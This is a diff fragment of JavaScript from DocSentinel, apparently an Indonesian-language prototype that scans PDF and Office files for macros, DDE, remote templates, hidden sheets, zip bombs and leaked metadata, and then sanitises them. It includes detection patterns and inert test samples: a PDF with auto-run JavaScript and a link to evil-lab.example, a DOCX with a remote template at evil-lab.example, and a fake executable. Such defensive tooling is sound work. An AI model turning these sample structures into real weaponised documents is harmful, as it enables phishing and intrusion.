+  if(hex)add(item,'pdf.obf','Nama objek hex: '+[...new Set(hex)].slice(0,4).join(', '));
+  if(/\/Filter\s*\[\s*\/\w+\s*\/\w+/.test(t))add(item,'pdf.obf','Beberapa filter berlapis pada satu stream');
+  let k=0;for(const m of t.matchAll(/\/URI\s*\(([^)]*)\)/g)){add(item,'pdf.uri',m[1]);extractIocs(item,m[1]);k++}
+  const g=n=>{const m=t.match(new RegExp('/'+n+'\\s*\\(([^)]*)\\)'));return m?m[1]:''};
+  const au=g('Author'),pr=g('Producer')||g('Creator'),ti=g('Title');
+  if(ti)item.meta.push({key:'title',label:'Judul',value:ti,pts:0});
+  if(au)item.meta.push({key:'author',label:'Penulis',value:au,pts:10});
+  if(pr)item.meta.push({key:'app',label:'Aplikasi pembuat',value:pr,pts:5});
+}
+
+/* ===== Analisis OOXML ===== */
+const part=async(b,en,name)=>{const e=en.find(x=>x.name===name);return e?dec.decode(await extract(b,e)):null};
+const xv=(s,re)=>{const m=s&&s.match(re);return m?decXml(m[1]).trim():''};
+async function scanOoxml(item,b,en){
+  const names=en.map(e=>e.name);
+  const vba=names.filter(n=>/vbaProject\.bin$/i.test(n));
+  if(vba.length)add(item,'off.macro',vba.join(', '));
+  const ole=names.filter(n=>/\/(embeddings|activeX)\//i.test(n));
+  if(ole.length)add(item,'off.ole',ole.join(', '));
+  let scanned=0;
+  for(const e of en){
+    if(scanned>=60)break;
+    if(!/\.(xml|rels)$/i.test(e.name)||e.usize>2*1048576)continue;
+    scanned++;
+    const s=dec.decode(await extract(b,e));
+    if(/\.rels$/i.test(e.name)){
+      for(const m of s.matchAll(/<Relationship\b[^>]*>/g)){
+        const r=m[0];if(!/TargetMode="External"/i.test(r))continue;
+        const ty=(r.match(/Type="([^"]*)"/)||[])[1]||'',tg=decXml((r.match(/Target="([^"]*)"/)||[])[1]||'');
+        if(tg==='about:blank')continue;
+        if(/attachedTemplate$/i.test(ty))add(item,'off.template',tg);
+        else if(/externalLink/i.test(ty))add(item,'off.extlink',tg);
+        extractIocs(item,tg);
+      }
+    }else{
+      if(/<w:instrText[^>]*>[^<]*\bDDE(AUTO)?\b/i.test(s)||/w:instr="[^"]*\bDDE(AUTO)?\b/i.test(s))add(item,'off.dde',e.name);
+      if(e.name==='xl/workbook.xml')for(const m of s.matchAll(/<sheet\b[^>]*>/g)){const st=(m[0].match(/state="(\w+)"/)||[])[1],nm=(m[0].match(/name="([^"]*)"/)||[])[1];if(st==='hidden')add(item,'off.hidden',nm);if(st==='veryHidden')add(item,'off.veryhidden',nm)}
+      if(/^(word|xl|ppt)\/(?!_rels)/.test(e.name))extractIocs(item,s);
+    }
+  }
+  const core=await part(b,en,'docProps/core.xml'),app=await part(b,en,'docProps/app.xml');
+  const M=(key,label,value,pts)=>{if(value)item.meta.push({key,label,value,pts})};
+  M('title','Judul',xv(core,/<dc:title>([^<]*)</),0);
+  M('author','Penulis',xv(core,/<dc:creator>([^<]*)</),10);
+  M('last','Diubah terakhir oleh',xv(core,/<cp:lastModifiedBy>([^<]*)</),10);
+  M('company','Perusahaan',xv(app,/<Company>([^<]*)</),15);
+  const ap=xv(app,/<Application>([^<]*)</),av=xv(app,/<AppVersion>([^<]*)</);
+  M('app','Aplikasi pembuat',ap&&ap!=='DocSentinel CDR'?ap+(av?' '+av:''):'',5);
+  M('created','Dibuat',xv(core,/<dcterms:created[^>]*>([^<]*)</),0);
+  M('modified','Diubah',xv(core,/<dcterms:modified[^>]*>([^<]*)</),0);
+  M('rev','Revisi',xv(core,/<cp:revision>([^<]*)</),0);
+  const cm=names.filter(n=>/(comments[^/]*\.xml)$/.test(n));let nc=0;
+  for(const n of cm){const s=await part(b,en,n);nc+=(s.match(/<w:comment\b|<comment\b/g)||[]).length}
+  M('comments','Komentar tertinggal',nc?nc+' komentar':'',15);
+  const doc=await part(b,en,'word/document.xml');
+  if(doc){const ins=(doc.match(/<w:ins\b/g)||[]).length,del=(doc.match(/<w:del\b/g)||[]).length;M('tracked','Perubahan terlacak (tracked changes)',ins+del?`${ins} penyisipan, ${del} penghapusan`:'',20)}
+  for(const e of en.filter(x=>/\/media\/[^/]+\.jpe?g$/i.test(x.name))){
+    const g=exifGps(await extract(b,e));
+    if(g&&g.present){item.gps={file:e.name,lat:g.lat,lon:g.lon};M('gps','Koordinat GPS pada gambar',g.lat!=null?`${g.lat.toFixed(5)}, ${g.lon.toFixed(5)} (${e.name})`:e.name,30)}
+  }
+}
+
+/* ===== Hasil akhir: skor, ATT&CK, korelasi feed ===== */
+function finalize(item){
+  const oldFp=(item.findings.find(f=>f.rule==='ioc.feed')||{}).fp||false;
+  item.findings=item.findings.filter(f=>f.rule!=='ioc.feed');
+  const hits=[];for(const i of item.iocs){i.feed=matchFeed(i);if(i.feed)hits.push(i)}
+  if(hits.length)item.findings.push({rule:'ioc.feed',fp:oldFp,evidence:hits.map(i=>defang(i.value,i.type)+'  ← '+i.feed.label).join('\n')});
+  item.findings.sort((a,b)=>SEVRANK[RULES[a.rule].sev]-SEVRANK[RULES[b.rule].sev]);
+  let risk=0;const at=new Set();
+  for(const f of item.findings){if(f.fp)continue;const r=RULES[f.rule];risk+=r.pts;r.attack.forEach(x=>at.add(x))}
+  item.risk=Math.min(100,risk);item.level=level(item.risk);
+  if(item.risk>=25)at.add('T1566.001');
+  item.attack=[...at].sort();
+  item.privacy=Math.min(100,item.meta.reduce((a,m)=>a+(m.pts||0),0));item.plevel=plevel(item.privacy);
+}
+
+/* ===== Alur utama analisis ===== */
+async function analyzeBytes(name,bytes,opts={}){
+  const item={id:uid(),name,size:bytes.length,time:new Date(),sample:!!opts.sample,findings:[],iocs:[],meta:[],status:'ok',risk:0,privacy:0,level:'low',plevel:'low',attack:[]};
+  item.sha=await sha256(bytes);
+  const reject=r=>{item.status='ditolak';item.reason=r;return item};
+  if(bytes.length>MAXSIZE)return reject('Ukuran melebihi batas '+fmtSize(MAXSIZE));
+  const ext=(name.split('.').pop()||'').toLowerCase(),kind=sniff(bytes);
+  if(kind==='exe')return reject(`Tanda tangan berkas "MZ" (executable Windows). Ekstensi .${ext} tidak sesuai isi.`);
+  if(kind==='unknown')return reject('Format tidak dikenali atau tidak didukung.');
+  if(EXPECT[ext]&&EXPECT[ext]!==kind)return reject(`Ekstensi .${ext} tidak sesuai dengan isi berkas (terdeteksi: ${KIND[kind]}).`);
+  item.kind=KIND[kind];
+  try{
+    if(kind==='pdf')scanPdf(item,bytes);
+    else if(kind==='zip'){
+      const en=readZip(bytes);
+      const total=en.reduce((a,e)=>a+e.usize,0),comp=en.reduce((a,e)=>a+e.csize,0)||1;
+      if(en.length>MAXENTRIES)return reject(`Terlalu banyak entri arsip (${en.length}, batas ${MAXENTRIES}).`);
+      if(total>MAXTOTAL)return reject(`Ukuran hasil ekstraksi ${fmtSize(total)} melebihi batas ${fmtSize(MAXTOTAL)}.`);
+      if(total/comp>MAXRATIO||en.some(e=>e.usize>1048576&&e.usize/(e.csize||1)>MAXRATIO))return reject(`Rasio kompresi ${Math.round(total/comp)}:1 melebihi batas ${MAXRATIO}:1 (indikasi zip bomb). Tidak ada yang diekstrak.`);
+      if(!en.some(e=>e.name==='[Content_Types].xml'))return reject('ZIP bukan paket Office Open XML.');
+      item.entries=en.length;
+      await scanOoxml(item,bytes,en);
+    }else if(kind==='ole'){
+      const t=dec.decode(bytes);
+      if(/Macros|VBA/.test(t))add(item,'off.macro','Aliran VBA terdeteksi (analisis rinci memakai olevba di backend)');
+      extractIocs(item,t);
+    }
+  }catch(e){return reject('Gagal membaca struktur berkas: '+e.message)}
+  extractIocs(item,'');
+  addIoc(item,'sha256',item.sha);
+  finalize(item);
+  return item;
+}
+/* ===== Sampel uji aman (dibuat di browser; di repo: scripts/make_samples.py) ===== */
+const XH='<?xml version="1.0" encoding="UTF-8" standalone="yes"?>';
+const NS_PKG='http://schemas.openxmlformats.org/package/2006/relationships';
+const RT='http://schemas.openxmlformats.org/officeDocument/2006/relationships/';
+const F=(name,data)=>({name,data:typeof data==='string'?enc.encode(data):data});
+function coreXml(o){return XH+'<cp:coreProperties xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties" xmlns:dc="http://purl.org/dc/elements/1.1/" xmlns:dcterms="http://purl.org/dc/terms/" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance">'+(o.title?`<dc:title>${o.title}</dc:title>`:'')+(o.creator?`<dc:creator>${o.creator}</dc:creator>`:'')+(o.last?`<cp:lastModifiedBy>${o.last}</cp:lastModifiedBy>`:'')+(o.rev?`<cp:revision>${o.rev}</cp:revision>`:'')+(o.created?`<dcterms:created xsi:type="dcterms:W3CDTF">${o.created}</dcterms:created>`:'')+(o.modified?`<dcterms:modified xsi:type="dcterms:W3CDTF">${o.modified}</dcterms:modified>`:'')+'</cp:coreProperties>'}
+function appXml(o){return XH+'<Properties xmlns="http://schemas.openxmlformats.org/officeDocument/2006/extended-properties">'+(o.app?`<Application>${o.app}</Application>`:'')+(o.ver?`<AppVersion>${o.ver}</AppVersion>`:'')+(o.company?`<Company>${o.company}</Company>`:'')+'</Properties>'}
+const relsXml=a=>XH+`<Relationships xmlns="${NS_PKG}">`+a.join('')+'</Relationships>';
+function mkDocx(o){
+  const ov=(p,t)=>`<Override PartName="${p}" ContentType="${t}"/>`;
+  const ct=XH+'<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Default Extension="jpg" ContentType="image/jpeg"/>'+ov('/word/document.xml','application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml')+ov('/docProps/core.xml','application/vnd.openxmlformats-package.core-properties+xml')+ov('/docProps/app.xml','application/vnd.openxmlformats-officedocument.extended-properties+xml')+'</Types>';
+  const body=o.body||'<w:p><w:r><w:t>Dokumen contoh DocSentinel</w:t></w:r></w:p>';
+  return writeZip([F('[Content_Types].xml',ct),F('_rels/.rels',relsXml([`<Relationship Id="rId1" Type="${RT}officeDocument" Target="word/document.xml"/>`,`<Relationship Id="rId2" Type="http://schemas.openxmlformats.org/package/2006/relationships/metadata/core-properties" Target="docProps/core.xml"/>`,`<Relationship Id="rId3" Type="${RT}extended-properties" Target="docProps/app.xml"/>`])),F('word/document.xml',XH+`<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body>${body}</w:body></w:document>`),F('docProps/core.xml',coreXml(o.core||{})),F('docProps/app.xml',appXml(o.app||{})),...(o.extra||[])]);
+}
+const PDF_HEAD='%PDF-1.4\n1 0 obj\n<< /Type /Catalog /Pages 2 0 R ';
+const PDF_TAIL='2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] >>\nendobj\n';
+const SAMPLES=[
+ {id:'pdf-clean',t:'T1',label:'PDF bersih',desc:'Dokumen teks biasa',build:async()=>({name:'laporan-triwulan.pdf',bytes:enc.encode(PDF_HEAD+'>>\nendobj\n'+PDF_TAIL+'4 0 obj\n<< /Title (Laporan Triwulan) /Author (Bagian Keuangan) /Producer (LibreOffice 24.2) >>\nendobj\ntrailer\n<< /Root 1 0 R /Info 4 0 R >>\n%%EOF\n')})},
+ {id:'pdf-js',t:'T2',label:'PDF dengan aksi otomatis',desc:'JS uji, OpenAction, URI ke evil-lab.example',build:async()=>({name:'tagihan-ref-2291.pdf',bytes:enc.encode(PDF_HEAD+'/OpenAction 5 0 R >>\nendobj\n'+PDF_TAIL+'4 0 obj\n<< /Author (Tim Lab) /Producer (make_samples) >>\nendobj\n5 0 obj\n<< /S /JavaScript /JS (app.alert\\(\'Uji DocSentinel: tidak berbahaya\'\\);) >>\nendobj\n6 0 obj\n<< /Type /Annot /Subtype /Link /A << /S /URI /URI (http://evil-lab.example/lapor?id=1) >> >>\nendobj\ntrailer\n<< /Root 1 0 R /Info 4 0 R >>\n%%EOF\n')})},
+ {id:'docx-template',t:'T3',label:'DOCX remote template',desc:'Templat eksternal ke evil-lab.example',build:async()=>({name:'Invoice-Desember.docx',bytes:mkDocx({core:{creator:'Admin',created:'2026-12-01T08:00:00Z',modified:'2026-12-01T08:05:00Z'},app:{app:'Microsoft Office Word'},extra:[F('word/settings.xml',XH+'<w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><w:attachedTemplate r:id="rId1"/></w:settings>'),F('word/_rels/settings.xml.rels',relsXml([`<Relationship Id="rId1" Type="${RT}attachedTemplate" Target="http://evil-lab.example/tpl/invoice.dotm" TargetMode="External"/>`]))]})})},
+ {id:'xlsx-macro',t:'T4',label:'XLSX dengan stub makro',desc:'Placeholder vbaProject.bin, sheet tersembunyi, link eksternal',build:async()=>{
+   const ct=XH+'<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Default Extension="bin" ContentType="application/vnd.ms-office.vbaProject"/><Override PartName="/xl/workbook.xml" ContentType="application/vnd.ms-excel.sheet.macroEnabled.main+xml"/></Types>';
+   const wb=XH+'<workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><sheets><sheet name="Ringkasan" sheetId="1" r:id="rId1" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"/><sheet name="Data" sheetId="2" state="hidden" r:id="rId2" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"/></sheets></workbook>';
+   return{name:'rekap-penjualan.xlsm',bytes:writeZip([F('[Content_Types].xml',ct),F('_rels/.rels',relsXml([`<Relationship Id="rId1" Type="${RT}officeDocument" Target="xl/workbook.xml"/>`])),F('xl/workbook.xml',wb),F('xl/vbaProject.bin','DOCSENTINEL-TEST-STUB: placeholder, bukan makro nyata'),F('xl/externalLinks/externalLink1.xml',XH+'<externalLink xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"/>'),F('xl/externalLinks/_rels/externalLink1.xml.rels',relsXml([`<Relationship Id="rId1" Type="${RT}externalLinkPath" Target="http://data.contoh.example/laporan.xlsx" TargetMode="External"/>`])),F('docProps/core.xml',coreXml({creator:'Tim Penjualan'}))])};
+ }},
+ {id:'docx-leak',t:'T5',label:'DOCX metadata bocor',desc:'Penulis, perusahaan, komentar, tracked changes, GPS',build:async()=>({name:'proposal-klien.docx',bytes:mkDocx({core:{title:'Proposal Klien',creator:'Budi Santoso',last:'Siti Rahma',rev:'14',created:'2026-10-02T03:10:00Z',modified:'2026-11-28T09:41:00Z'},app:{app:'Microsoft Office Word',ver:'16.0000',company:'PT Contoh Nusantara'},body:'<w:p><w:r><w:t>Penawaran harga </w:t></w:r><w:ins w:id="1" w:author="Budi"><w:r><w:t>diskon 15%</w:t></w:r></w:ins><w:del w:id="2" w:author="Siti"><w:r><w:delText>margin 32%</w:delText></w:r></w:del><w:ins w:id="3" w:author="Siti"><w:r><w:t> untuk klien</w:t></w:r></w:ins></w:p>',extra:[F('word/comments.xml',XH+'<w:comments xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:comment w:id="0" w:author="Budi"><w:p><w:r><w:t>Jangan kirim angka internal ke klien</w:t></w:r></w:p></w:comment><w:comment w:id="1" w:author="Siti"><w:p><w:r><w:t>Cek ulang dengan Pak Dedi</w:t></w:r></w:p></w:comment></w:comments>'),F('word/media/image1.jpg',mkJpegGps())]})})},
+ {id:'fake-pdf',t:'T6',label:'File palsu berekstensi .pdf',desc:'Isi bukan PDF (tanda tangan executable)',build:async()=>({name:'faktur.pdf',bytes:concat([new Uint8Array([0x4D,0x5A,0x90,0]),enc.encode('DOCSENTINEL-TEST: bukan PDF, bukan program nyata')])})},
+ {id:'zip-bomb',t:'T7',label:'Arsip rasio ekstrem',desc:'Sintetis kecil (20 MB nol, terkompresi)',build:async()=>{
+   const z=new Uint8Array(20*1048576),c=await deflateRaw(z);
+   const ct=XH+'<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>';
+   return{name:'rekap.docx',bytes:writeZip([F('[Content_Types].xml',ct),{name:'word/padding.bin',data:c,method:8,usize:z.length,crc:crc32(z)}])};
+ }}
+];
+
+/* ===== Sanitizer (di aplikasi sebenarnya: analyzer/sanitizer.py, lalu dianalisis ulang) ===== */
+async function sanitizeOoxml(bytes){
+  const en=readZip(bytes),out=[],log=[];
+  const removed=en.filter(e=>/vbaProject\.bin$|\/(embeddings|activeX)\//i.test(e.name)).map(e=>e.name);
+  for(const e of en){
+    if(removed.includes(e.name)){log.push('Hapus bagian '+e.name);continue}
+    let d=await extract(bytes,e);
+    if(e.name==='[Content_Types].xml'&&removed.length){
+      let s=dec.decode(d);
+      for(const r of removed)s=s.replace(new RegExp('<Override[^>]*PartName="/'+r.replace(/[.*+?^${}()|[\]\\]/g,'\\$&')+'"[^>]*/>','g'),'');
+      d=enc.encode(s);
+    }else if(/\.rels$/i.test(e.name)){
+      let s=dec.decode(d),n=0;
+      s=s.replace(/<Relationship\b[^>]*>/g,r=>{
+        if(removed.some(x=>r.includes(x.split('/').pop()))){n++;return''}
+        if(/TargetMode="External"/i.test(r)&&!/Target="about:blank"/.test(r)){n++;return r.replace(/Target="[^"]*"/,'Target="about:blank"')}
+        return r;
+      });
+      if(n)log.push(`Netralkan ${n} relasi di ${e.name}`);
+      d=enc.encode(s);
+    }else if(e.name==='docProps/core.xml'){d=enc.encode(coreXml({}));log.push('Kosongkan metadata inti (penulis, revisi, waktu)')}
+    else if(e.name==='docProps/app.xml'){d=enc.encode(appXml({app:'DocSentinel CDR'}));log.push('Kosongkan properti aplikasi dan perusahaan')}
+    else if(/comments[^/]*\.xml$/.test(e.name)){d=enc.encode(XH+'<w:comments xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"/>');log.push('Hapus komentar di '+e.name)}
+    else if(e.name==='xl/workbook.xml'){let s=dec.decode(d);const b=s;s=s.replace(/ state="(hidden|veryHidden)"/g,'');if(s!==b)log.push('Tampilkan sheet tersembunyi agar dapat ditinjau');d=enc.encode(s)}
+    else if(e.name==='word/document.xml'){
+      let s=dec.decode(d);const b=s;
+      s=s.replace(/<w:del\b[^>]*>[\s\S]*?<\/w:del>/g,'').replace(/<\/?w:ins\b[^>]*>/g,'');
+      if(s!==b)log.push('Terima semua perubahan terlacak (hapus riwayat revisi)');
+      d=enc.encode(s);
+    }else if(/\/media\/[^/]+\.jpe?g$/i.test(e.name)&&exifGps(d)){d=stripExif(d);log.push('Hapus EXIF GPS dari '+e.name)}
+    out.push({name:e.name,data:d});
+  }
+  return{bytes:writeZip(out),log};
+}
+
+/* ===== Laporan dan ekspor ===== */
+function reportMd(it){
+  const L=[`# Laporan analisis DocSentinel`,'',`- Berkas: \`${it.name}\``,`- Jenis: ${it.kind}`,`- Ukuran: ${fmtSize(it.size)}`,`- SHA-256: \`${it.sha}\``,`- Waktu: ${it.time.toISOString()}`,'',`## Ringkasan`,'',`- Skor risiko: **${it.risk}/100 (${LV[it.level]})**`,`- Paparan privasi: **${it.privacy}/100 (${LV[it.plevel]})**`,`- Teknik ATT&CK: ${it.attack.map(a=>a+' '+ATT[a][0]).join(', ')||'-'}`,'',`## Temuan`,''];
+  if(!it.findings.length)L.push('Tidak ada temuan.');
+  for(const f of it.findings){const r=RULES[f.rule];L.push(`### ${r.t} (${r.sev}, +${r.pts})${f.fp?' [false positive]':''}`,'',r.rec);if(f.evidence)L.push('','```',f.evidence,'```');L.push('')}
+  L.push('## IOC','','| Tipe | Nilai (defanged) | Watchlist |','| --- | --- | --- |');
+  for(const i of it.iocs)L.push(`| ${i.type} | \`${defang(i.value,i.type)}\` | ${i.feed?i.feed.label:'-'} |`);
+  L.push('','## Metadata','');
+  if(!it.meta.length)L.push('Tidak ada metadata sensitif.');
+  for(const m of it.meta)L.push(`- ${m.label}: ${m.value}`);
+  L.push('','## Batasan','','Analisis statis, indikatif. Tidak ada eksekusi dokumen. Verifikasi manual untuk keputusan penting.');
+  return L.join('\n');
+}
+function stixBundle(it){
+  const now=new Date().toISOString().replace(/\.\d+Z$/,'.000Z'),q=v=>v.replace(/\\/g,'\\\\').replace(/'/g,"\\'");
+  const pat=i=>i.type==='url'?`[url:value = '${q(i.value)}']`:i.type==='domain'?`[domain-name:value = '${q(i.value)}']`:i.type==='ip'?`[ipv4-addr:value = '${q(i.value)}']`:i.type==='email'?`[email-addr:value = '${q(i.value)}']`:`[file:hashes.'SHA-256' = '${q(i.value)}']`;
+  return{type:'bundle',id:'bundle--'+uid(),objects:it.iocs.map(i=>({type:'indicator',spec_version:'2.1',id:'indicator--'+uid(),created:now,modified:now,name:`DocSentinel ${i.type}: ${defang(i.value,i.type)}`,description:`Diekstrak dari ${it.name}`,pattern:pat(i),pattern_type:'stix',valid_from:now,labels:[i.feed?'malicious-activity':'anomalous-activity']}))};
+}
+function iocCsv(it){return['type,value,watchlist',...it.iocs.map(i=>`${i.type},"${i.value.replace(/"/g,'""')}",${i.feed?'"'+i.feed.label.replace(/"/g,'""')+'"':''}`)].join('\n')}
+/* ===== Keadaan dan helper UI ===== */
+const HISTORY=[],BYTES=new Map();
+let CUR=null,TAB='temuan',RAW=false,REP='md';
+const byId=id=>HISTORY.find(h=>h.id===id);
+const fmtTime=d=>d.toLocaleString('id-ID',{day:'2-digit',month:'short',hour:'2-digit',minute:'2-digit'});
+let tt;function toast(m){const t=$('#toast');t.textContent=m;t.hidden=false;clearTimeout(tt);tt=setTimeout(()=>t.hidden=true,2200)}
+function copy(text){
+  const fb=()=>{const a=document.createElement('textarea');a.value=text;document.body.appendChild(a);a.select();try{document.execCommand('copy');toast('Disalin')}catch(e){toast('Salin manual dari kotak teks')}a.remove()};
+  try{navigator.clipboard.writeText(text).then(()=>toast('Disalin'),fb)}catch(e){fb()}
+}
+const COL={low:'var(--ok)',medium:'var(--warn)',high:'var(--bad)',critical:'var(--crit)'};
+function gauge(val,lv,label){
+  const c=2*Math.PI*34,d=c*val/100;
+  return `<div class="gauge"><svg width="92" height="92" viewBox="0 0 92 92" role="img" aria-label="${label} ${val} dari 100"><circle cx="46" cy="46" r="34" fill="none" stroke="var(--line)" stroke-width="9"/><circle cx="46" cy="46" r="34" fill="none" stroke="${COL[lv]}" stroke-width="9" stroke-dasharray="${d} ${c}" transform="rotate(-90 46 46)"/><text x="46" y="52" text-anchor="middle" style="font:600 22px var(--sans);fill:var(--ink)">${val}</text></svg><span>${label}</span><span class="pill ${lv}">${LV[lv]}</span></div>`;
+}
+const ok=()=>HISTORY.filter(h=>h.status==='ok');
+
+/* ===== Alur analisis ===== */
+function setStatus(m){$('#status').textContent=m||''}
+async function run(name,bytes,sample){
+  setStatus('Menganalisis '+name+' …');
+  const it=await analyzeBytes(name,bytes,{sample});
+  const dup=HISTORY.findIndex(h=>h.sha===it.sha);if(dup>=0){BYTES.delete(HISTORY[dup].id);HISTORY.splice(dup,1)}
+  HISTORY.unshift(it);BYTES.set(it.id,bytes);CUR=it.id;TAB='temuan';
+  setStatus(it.status==='ok'?`Selesai: ${name}, risiko ${it.risk}/100.`:`Ditolak oleh Intake: ${name}.`);
+  renderAll();return it;
+}
+async function runSample(id,quiet){const s=SAMPLES.find(x=>x.id===id),b=await s.build();const it=await run(b.name,b.bytes,true);if(quiet)setStatus('');return it}
+async function onFile(f){if(!f)return;run(f.name,new Uint8Array(await f.arrayBuffer()),false)}
+
+/* ===== Tampilan hasil ===== */
+function tabs(){return[['temuan','Temuan'],['ioc','IOC'],['meta','Metadata'],['san','Sanitasi'],['rep','Laporan']].map(([k,l])=>`<button role="tab" aria-selected="${TAB===k}" data-act="tab" data-v="${k}">${l}</button>`).join('')}
+function panelFindings(it){
+  if(!it.findings.length)return'<p class="muted">Tidak ada temuan. Dokumen tidak menunjukkan indikator yang dikenal aturan saat ini.</p>';
+  const cnt={};it.findings.forEach(f=>{const s=RULES[f.rule].sev;cnt[s]=(cnt[s]||0)+1});
+  const head='<div class="chips" style="margin-bottom:6px">'+Object.keys(SEVRANK).filter(s=>cnt[s]).map(s=>`<span class="pill ${s}">${cnt[s]} ${s}</span>`).join('')+'</div>';
+  return head+it.findings.map((f,i)=>{const r=RULES[f.rule];return`<div class="finding ${r.sev}${f.fp?' fp':''}"><span class="bar"></span><div><h3>${esc(r.t)} <span class="pill ${r.sev}">${r.sev}</span>${f.fp?' <span class="pill">false positive</span>':''}</h3><p>${esc(r.rec)}</p>${f.evidence?`<div class="ev">${esc(f.evidence).replace(/\n/g,'<br>')}</div>`:''}<div class="row" style="margin-top:8px"><button class="btn sm" data-act="fp" data-v="${i}">${f.fp?'Batalkan false positive':'Tandai false positive'}</button>${r.attack.map(a=>`<span class="chip">${a}</span>`).join('')}</div></div><div class="pts">${f.fp?'0':'+'+r.pts}</div></div>`}).join('');
+}
+function panelIoc(it){
+  const rows=it.iocs.map(i=>`<tr><td><span class="pill">${i.type}</span></td><td class="mono">${esc(RAW?i.value:defang(i.value,i.type))}</td><td>${i.feed?`<span class="pill high">${esc(i.feed.label)}</span>`:'<span class="muted">-</span>'}</td><td><button class="btn sm" data-act="copyv" data-v="${esc(RAW?i.value:defang(i.value,i.type))}">Salin</button></td></tr>`).join('');
+  return`<div class="row" style="justify-content:space-between;margin-bottom:8px"><span class="muted" style="font-size:13px">Indikator tidak pernah dikunjungi atau di-resolve.</span><div class="seg"><button data-act="raw" data-v="0" aria-pressed="${!RAW}">Defanged</button><button data-act="raw" data-v="1" aria-pressed="${RAW}">Asli</button></div></div><div class="tblwrap"><table class="tbl"><thead><tr><th>Tipe</th><th>Nilai</th><th>Watchlist</th><th></th></tr></thead><tbody>${rows}</tbody></table></div>`;
+}
+function panelMeta(it){
+  if(!it.meta.length)return'<p class="muted">Tidak ada metadata sensitif yang terbaca.</p>';
+  const g=it.gps?`<p style="margin:12px 0 0">${it.gps.lat!=null?`Koordinat <b class="mono">${it.gps.lat.toFixed(5)}, ${it.gps.lon.toFixed(5)}</b> dapat dipetakan ke lokasi pengambilan gambar (lintang negatif = selatan).`:'EXIF GPS terdeteksi.'}</p>`:'';
+  return`<div class="tblwrap"><table class="tbl"><thead><tr><th>Bidang</th><th>Nilai</th><th>Poin privasi</th></tr></thead><tbody>${it.meta.map(m=>`<tr><td>${esc(m.label)}</td><td class="mono">${esc(m.value)}</td><td class="mono">${m.pts?'+'+m.pts:'0'}</td></tr>`).join('')}</tbody></table></div>${g}`;
+}
+function panelSan(it){
+  if(!/Open XML/.test(it.kind||''))return'<p class="muted">Sanitasi PDF memakai pikepdf di aplikasi sebenarnya (hapus JavaScript, aksi, file tertanam, metadata). Prototipe ini menyanitasi dokumen Office Open XML.</p>';
+  const c=it.clean;
+  const btn=`<button class="btn primary" data-act="san">${c?'Jalankan ulang sanitasi':'Jalankan sanitasi'}</button>`;
+  if(!c)return`<p class="muted" style="margin-top:0">Membuat salinan bersih: makro, objek tertanam, tautan eksternal, metadata, komentar, dan riwayat revisi dihapus, lalu salinan dianalisis ulang untuk verifikasi.</p>${btn}`;
+  if(c.bad)return`<p>Salinan bersih gagal diverifikasi: ${esc(c.bad)}</p>${btn}`;
+  const row=(l,a,b)=>`<tr><td>${l}</td><td class="mono">${a}</td><td class="mono"><b>${b}</b></td></tr>`;
+  const act=it.findings.filter(f=>!f.fp).length,act2=c.after.findings.filter(f=>!f.fp).length;
+  return`${btn}<div class="tblwrap" style="margin-top:12px"><table class="tbl"><thead><tr><th>Ukuran</th><th>Sebelum</th><th>Sesudah</th></tr></thead><tbody>${row('Skor risiko',it.risk,c.after.risk)}${row('Paparan privasi',it.privacy,c.after.privacy)}${row('Temuan aktif',act,act2)}${row('IOC (tanpa hash)',it.iocs.filter(i=>i.type!=='sha256').length,c.after.iocs.filter(i=>i.type!=='sha256').length)}${row('Ukuran berkas',fmtSize(it.size),fmtSize(c.bytes.length))}</tbody></table></div><div class="eyebrow" style="margin-top:14px">Tindakan</div><ul>${c.log.map(l=>`<li>${esc(l)}</li>`).join('')||'<li>Tidak ada yang perlu dihapus.</li>'}</ul><p class="muted" style="font-size:13px">SHA-256 salinan bersih: <span class="mono">${esc(c.sha)}</span>. Unduhan berkas bersih tersedia di aplikasi sebenarnya; prototipe hanya memverifikasi hasilnya.</p>`;
+}
+function repText(it){return REP==='md'?reportMd(it):REP==='stix'?JSON.stringify(stixBundle(it),null,2):iocCsv(it)}
+function panelRep(it){
+  return`<div class="row" style="justify-content:space-between"><div class="seg">${[['md','Markdown'],['stix','STIX 2.1'],['csv','CSV IOC']].map(([k,l])=>`<button data-act="rep" data-v="${k}" aria-pressed="${REP===k}">${l}</button>`).join('')}</div><button class="btn primary sm" data-act="copyrep">Salin</button></div><pre class="out" id="repOut" tabindex="0">${esc(repText(it))}</pre>`;
+}
+function renderResult(){
+  const el=$('#result'),it=CUR&&byId(CUR);
+  if(!it){el.innerHTML='';return}
+  if(it.status!=='ok'){el.innerHTML=`<div class="card rej"><div class="eyebrow">Intake</div><h2 style="font-size:18px;margin:4px 0 8px">Ditolak: ${esc(it.name)}</h2><p style="margin:0 0 8px">${esc(it.reason)}</p><div class="kv"><span>Ukuran <b>${fmtSize(it.size)}</b></span><span>SHA-256 <b class="mono">${esc(it.sha.slice(0,16))}…</b></span></div><p class="muted" style="font-size:13px;margin:10px 0 0">Berkas tidak diteruskan ke analyzer dan tidak diekstrak. Penolakan tercatat di Riwayat.</p></div>`;return}
+  const panel={temuan:panelFindings,ioc:panelIoc,meta:panelMeta,san:panelSan,rep:panelRep}[TAB](it);
+  el.innerHTML=`<div class="stack">
